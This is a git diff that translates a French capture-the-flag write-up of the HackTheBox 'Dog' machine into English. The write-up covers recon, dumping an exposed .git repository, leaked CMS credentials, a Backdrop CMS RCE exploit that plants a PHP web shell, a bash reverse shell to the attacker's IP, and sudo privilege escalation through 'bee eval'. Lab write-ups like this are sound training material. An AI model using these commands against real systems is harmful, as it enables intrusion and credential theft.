@@ -35,21 +35,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (623).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (624).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.58 -oG allPorts
@@ -57,9 +57,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.58 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (625).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap 22,80:**
+**Port version scan with Nmap 22.80:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.11.58 -oN targeted 
@@ -71,23 +71,23 @@ nmap -sCV -p22,80 10.10.11.58 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (628).png" alt=""><figcaption></figcaption></figure>
 
-Nous découvrons un répertoire **.git**, indiquant un potentiel dépôt Git accessible publiquement. Le site utilise le CMS **Backdrop**.
+We discover a **.git** directory, indicating a potential publicly accessible Git repository. The site uses the **Backdrop** CMS.
 
 <figure><img src="../../../.gitbook/assets/image (629).png" alt=""><figcaption></figcaption></figure>
 
-**Enumeration avec Gobuster**
+**Enumeration with Gobuster**
 
 ```bash
 gobuster dir -u http://10.10.11.58 -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
 ```
 
-Nous trouvons plusieurs répertoires intéressants, dont **.git**.
+We find several interesting directories, including **.git**.
 
 <figure><img src="../../../.gitbook/assets/image (630).png" alt=""><figcaption></figcaption></figure>
 
-**Dump du dépôt Git**
+**Git repository dump**
 
-Nous récupérons le contenu du dépôt avec :
+We retrieve the contents of the repository with:
 
 ```git
 git-dumper http://10.10.11.58/.git .git
@@ -95,29 +95,29 @@ git-dumper http://10.10.11.58/.git .git
 
 <figure><img src="../../../.gitbook/assets/image (631).png" alt=""><figcaption></figcaption></figure>
 
-Nous trouvons un fichier **settings.php** contenant un mot de passe :
+We find a **settings.php** file containing a password:
 
 <figure><img src="../../../.gitbook/assets/image (632).png" alt=""><figcaption></figcaption></figure>
 
-Nous effectuons une recherche sur les emails enregistrés avec :
+We search emails saved with:
 
 ```bash
 find .git -type f -exec grep -E '@dog' {} +
 ```
 
-Nous trouvons l'email suivant : **tiffany@dog.htb**.
+We find the following email: **tiffany@dog.htb**.
 
 <figure><img src="../../../.gitbook/assets/image (633).png" alt=""><figcaption></figcaption></figure>
 
 ## **Exploitation du CMS Backdrop (RCE)**
 
-Nous utilisons les identifiants trouvés pour nous connecter au CMS.
+We use the credentials found to connect to the CMS.
 
 <figure><img src="../../../.gitbook/assets/image (634).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche de vulnérabilités**
+**Search for vulnerabilities**
 
-Avec **searchsploit**, nous identifions une faille RCE :
+With **searchsploit**, we identify an RCE flaw:
 
 ```bash
 searchsploit -m php/webapps/52021.py
@@ -125,17 +125,17 @@ searchsploit -m php/webapps/52021.py
 
 <figure><img src="../../../.gitbook/assets/image (635).png" alt=""><figcaption></figcaption></figure>
 
-Nous exécutons l'exploit :
+We run the exploit:
 
 ```bash
 python3 52021.py http://10.10.11.58
 ```
 
-Cela génère un fichier ZIP contenant un shell PHP.
+This generates a ZIP file containing a PHP shell.
 
 <figure><img src="../../../.gitbook/assets/image (636).png" alt=""><figcaption></figcaption></figure>
 
-Nous compressons ensuite le shell en **tar.gz** :
+We then compress the shell into **tar.gz**:
 
 ```bash
 tar -czvf shell.tar.gz shell
@@ -143,19 +143,19 @@ tar -czvf shell.tar.gz shell
 
 <figure><img src="../../../.gitbook/assets/image (637).png" alt=""><figcaption></figcaption></figure>
 
-Nous l'injectons via **admin / installer / manual**.
+We inject it via **admin / installer / manual**.
 
 <figure><img src="../../../.gitbook/assets/image (638).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (639).png" alt=""><figcaption></figcaption></figure>
 
-**Exécution des commandes**
+**Order fulfillment**
 
-Nous trouvons un dossier **modules/cmd/** contenant **cmd.php**
+We find a folder **modules/cmd/** containing **cmd.php**
 
 <figure><img src="../../../.gitbook/assets/image (640).png" alt=""><figcaption></figcaption></figure>
 
-Nous permettant d'exécuter des commandes :
+Allowing us to execute orders:
 
 ```bash
 ifconfig 
@@ -165,13 +165,13 @@ ifconfig
 
 ### **Reverse Shell Backdrop CMS**
 
-Nous ouvrons un listener sur le port 443 :
+We open a listener on port 443:
 
 ```bash
 nc -nlvp 443 
 ```
 
-Nous injectons un payload :
+We inject a payload:
 
 ```bash
 bash -c "bash -i >&/dev/tcp/10.10.14.81/443 0>&1"
@@ -179,7 +179,7 @@ bash -c "bash -i >&/dev/tcp/10.10.14.81/443 0>&1"
 
 <figure><img src="../../../.gitbook/assets/image (642).png" alt=""><figcaption></figcaption></figure>
 
-Une fois connecté, nous stabilisons notre shell :
+Once connected, we stabilize our shell:
 
 ```bash
 script /dev/null -c bash
@@ -192,21 +192,21 @@ export SHELL=bash
 stty rows 44 columns 184
 ```
 
-## **Escalade de privilèges**
+## **Privilege escalation**
 
-### **Pivoting vers l'utilisateur johncusack**
+### **Pivoting to user johncusack**
 
-Nous listons les utilisateurs ayant un shell Bash valide :
+We list users with a valid Bash shell:
 
 ```bash
 cat /etc/passwd | grep "/bash"
 ```
 
-Nous trouvons **root, jobert et johncusack**.
+We find **root, jobert and johncusack**.
 
 <figure><img src="../../../.gitbook/assets/image (643).png" alt=""><figcaption></figcaption></figure>
 
-Nous tentons une réutilisation des identifiants et obtenons un accès avec :
+We attempt to reuse the credentials and obtain access with:
 
 ```bash
 su johncusack
@@ -219,29 +219,29 @@ BackDropJ2024DS2024
 
 <figure><img src="../../../.gitbook/assets/image (648).png" alt="" width="557"><figcaption></figcaption></figure>
 
-### **Escalade de privilèges avec le binaire Bee**
+### **Privilege escalation with the Bee binary**
 
-Nous vérifions les privilèges sudo :
+We check sudo privileges:
 
 ```bash
 sudo -l
 ```
 
-Nous pouvons exécuter **/usr/local/bin/bee** en tant que root.
+We can run **/usr/local/bin/bee** as root.
 
 <figure><img src="../../../.gitbook/assets/image (645).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse de Bee**
+**Analysis the Bee**
 
 {% hint style="info" %}
-Bee est un outil d'administration pour **Backdrop CMS**, similaire à **Drush** pour Drupal. Il permet l'exécution de diverses commandes.
+Bee is an administration tool for **Backdrop CMS**, similar to **Drush** for Drupal. It allows the execution of various commands.
 {% endhint %}
 
 `Usage: bee [global-options] [options] [arguments]`
 
 <figure><img src="../../../.gitbook/assets/image (646).png" alt=""><figcaption></figcaption></figure>
 
-Nous identifions l'option **eval**, qui permet d'exécuter du code PHP arbitraire.
+We identify the **eval** option, which allows executing arbitrary PHP code.
 
 <figure><img src="../../../.gitbook/assets/image (647).png" alt=""><figcaption></figcaption></figure>
 
